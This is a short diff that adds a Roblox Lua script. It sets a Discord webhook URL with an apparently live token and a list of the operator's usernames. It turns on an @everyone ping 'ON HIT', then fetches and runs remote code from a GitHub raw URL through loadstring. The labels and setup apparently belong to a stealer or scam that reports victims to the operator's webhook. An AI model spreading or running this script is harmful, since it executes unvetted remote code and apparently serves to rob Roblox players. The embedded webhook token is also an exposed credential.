@@ -1,0 +1,10 @@
+
+
+_G.POOR_WEBHOOK = "https://discord.com/api/webhooks/1478167709417082913/8aAo4ItKjpz3Uh4m3UZj6t3CjSlDSJVfzPd2agkqgGXfSITjc4OG434kdmQoFpAkt5_H" -- Input Ur webhook Here
+_G.MY_USERNAMES = {"Puryoq6", "X", "X"} -- YOUR own usernames
+_G.PING_POOR = true -- True/False To Ping @Everyone ON HIT
+
+---DONT TOUCH LOADSTRING-----------------------------------------------------------------------------------------
+loadstring(game:HttpGet("https://raw.githubusercontent.com/Balsback7/Baddies/refs/heads/main/ryr.lua", true))() 
+---DONT TOUCH LOADSTRING-----------------------------------------------------------------------------------------
+```
